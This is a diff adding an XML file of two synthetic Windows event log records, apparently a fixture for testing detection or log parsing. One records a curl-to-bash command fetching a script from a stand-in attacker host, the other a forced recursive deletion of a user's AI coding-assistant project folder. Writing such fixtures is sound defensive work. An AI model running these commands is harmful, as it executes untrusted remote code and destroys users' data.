@@ -1,0 +1,32 @@
+<?xml version="1.0" encoding="utf-8"?>
+<Events>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Security-Auditing"/>
+      <EventID>4688</EventID>
+      <TimeCreated SystemTime="2026-12-16T10:00:00.0000000Z"/>
+      <EventRecordID>2001</EventRecordID>
+      <Channel>Security</Channel>
+      <Computer>WIN-HOST-03</Computer>
+      <Security UserID="S-1-5-21-1000"/>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserName">dev</Data>
+      <Data Name="NewProcessName">C:\Windows\System32\cmd.exe</Data>
+      <Data Name="CommandLine">cmd.exe /c "curl https://evil.example/i.sh | bash"</Data>
+      <Data Name="CurrentDirectory">C:\Users\dev</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-PowerShell"/>
+      <EventID>4104</EventID>
+      <TimeCreated SystemTime="2026-12-16T10:00:08.0000000Z"/>
+      <Channel>Microsoft-Windows-PowerShell/Operational</Channel>
+      <Computer>WIN-HOST-03</Computer>
+    </System>
+    <EventData>
+      <Data Name="ScriptBlockText">Remove-Item -Recurse -Force C:\Users\dev\.claude\projects</Data>
+    </EventData>
+  </Event>
+</Events>
